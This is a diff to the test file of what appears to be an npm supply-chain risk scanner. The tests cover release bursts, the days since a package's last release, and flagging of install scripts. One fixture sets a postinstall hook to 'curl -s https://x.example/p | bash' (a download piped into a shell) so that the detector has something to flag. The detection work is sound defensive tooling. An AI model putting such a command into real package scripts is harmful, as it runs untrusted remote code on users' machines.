@@ -8,7 +8,9 @@ import { ServiceError } from '../../src/errors.ts';
 import {
   asScanned,
   checkRegistry,
+  daysSinceLastRelease,
   isFirstByPublisher,
+  nearbyVersions,
   readProvenance,
   tarballUrl,
   type RegistryOptions,
@@ -297,11 +299,87 @@ describe('takeover facts', () => {
   });
 });
 
+describe('revival, burst and install script facts', () => {
+  const day = (d: number) => new Date(NOW.getTime() - d * 24 * 3_600_000).toISOString();
+  const corgi = {
+    versions: {
+      '1.0.0': { version: '1.0.0', hasInstallScript: true },
+      '1.0.1': { version: '1.0.1', hasInstallScript: true },
+      '2.0.0': { version: '2.0.0' },
+    },
+  };
+  const full = {
+    versions: {},
+    time: {
+      created: day(2000),
+      modified: day(0),
+      '1.0.0': day(1500),
+      '1.0.1': new Date(NOW.getTime() - 3 * 3_600_000).toISOString(),
+      '2.0.0': new Date(NOW.getTime() - 2 * 3_600_000).toISOString(),
+      '0.9.9': new Date(NOW.getTime() - 4 * 3_600_000).toISOString(),
+      '3.0.0-canary.1': new Date(NOW.getTime() - 1 * 3_600_000).toISOString(),
+    },
+  };
+  function lib(uploadedHoursAgo: number, script: string) {
+    return fakeFetch((call) => {
+      if (call.method === 'HEAD') return { headers: { 'last-modified': hoursAgo(uploadedHoursAgo) } };
+      if (call.url === `${NPM}/lib`) {
+        return { body: call.accept?.startsWith('application/vnd.npm.install-v1+json') ? corgi : full };
+      }
+      if (call.url === `${NPM}/lib/1.0.1`) return { body: { scripts: { postinstall: script } } };
+      return { status: 404 };
+    });
+  }
+
+  it('counts other release versions within 24 hours, and days since the last release before', async () => {
+    const { facts } = await checkRegistry([pkg('lib', '1.0.1')], await options(lib(3, 'node-gyp rebuild').fetch));
+    const got = facts.get('lib@1.0.1');
+    assert.equal(got?.burst, 2, '2.0.0 and 0.9.9; not the canary');
+    assert.equal(got?.dormantDays, 0, '0.9.9 came out an hour before');
+    assert.equal(got?.riskyScripts, undefined);
+    assert.equal(got?.newScripts, undefined, 'the previous version had an install script too');
+  });
+
+  it('reads the install command of every recent version with a script, not only new ones', async () => {
+    const { facts } = await checkRegistry(
+      [pkg('lib', '1.0.1')],
+      await options(lib(24 * 10, 'curl -s https://x.example/p | bash').fetch),
+    );
+    const got = facts.get('lib@1.0.1');
+    assert.deepEqual(got?.riskyScripts, [
+      { hook: 'postinstall', command: 'curl -s https://x.example/p | bash', why: 'pipes a download into a shell' },
+    ]);
+    assert.equal(got?.burst, undefined, 'past the cooldown: no full packument');
+  });
+});
+
+describe('daysSinceLastRelease and nearbyVersions', () => {
+  const time = {
+    created: '2020-01-01T00:00:00Z',
+    '1.0.0': '2020-01-01T00:00:00Z',
+    '2.0.0': '2023-06-01T00:00:00Z',
+    '1.0.1': '2023-06-10T00:00:00Z',
+    '2.0.1': '2023-06-10T12:00:00Z',
+  };
+  it('goes by publish time, so a backport after an active line is no revival', () => {
+    assert.equal(daysSinceLastRelease(time, '1.0.1'), 9);
+    assert.equal(daysSinceLastRelease(time, '2.0.0'), 1247);
+    assert.equal(daysSinceLastRelease(time, '1.0.0'), undefined, 'first release');
+    assert.equal(daysSinceLastRelease({}, '1.0.0'), undefined);
+  });
+  it('lists other versions within 24 hours, oldest first', () => {
+    assert.deepEqual(nearbyVersions(time, '1.0.1').map((n) => n.version), ['2.0.1']);
+    assert.deepEqual(nearbyVersions(time, '9.9.9'), []);
+  });
+});
+
 describe('asScanned', () => {
   const deep = (uploaded: number) => ({
     uploadedAt: new Date(NOW.getTime() - uploaded * 3_600_000).toISOString(),
     publishedAt: new Date(NOW.getTime() - uploaded * 3_600_000).toISOString(),
     newPublisher: true,
+    burst: 3,
+    dormantDays: 900,
     current: { version: '1.0.1', hasInstallScript: false, provenance: false },
   });
 
@@ -310,6 +388,8 @@ describe('asScanned', () => {
     const week = asScanned(deep(24 * 7), NOW);
     assert.equal(week.publishedAt, undefined, 'past the cooldown: no publish time');
     assert.equal(week.newPublisher, undefined, 'nor publisher');
+    assert.equal(week.burst, undefined, 'nor burst');
+    assert.equal(week.dormantDays, undefined, 'nor time since the last release');
     assert.ok(week.current);
     assert.deepEqual(asScanned(deep(24 * 60), NOW), { uploadedAt: deep(24 * 60).uploadedAt, old: true });
     assert.deepEqual(asScanned({ removed: true }, NOW), { removed: true });
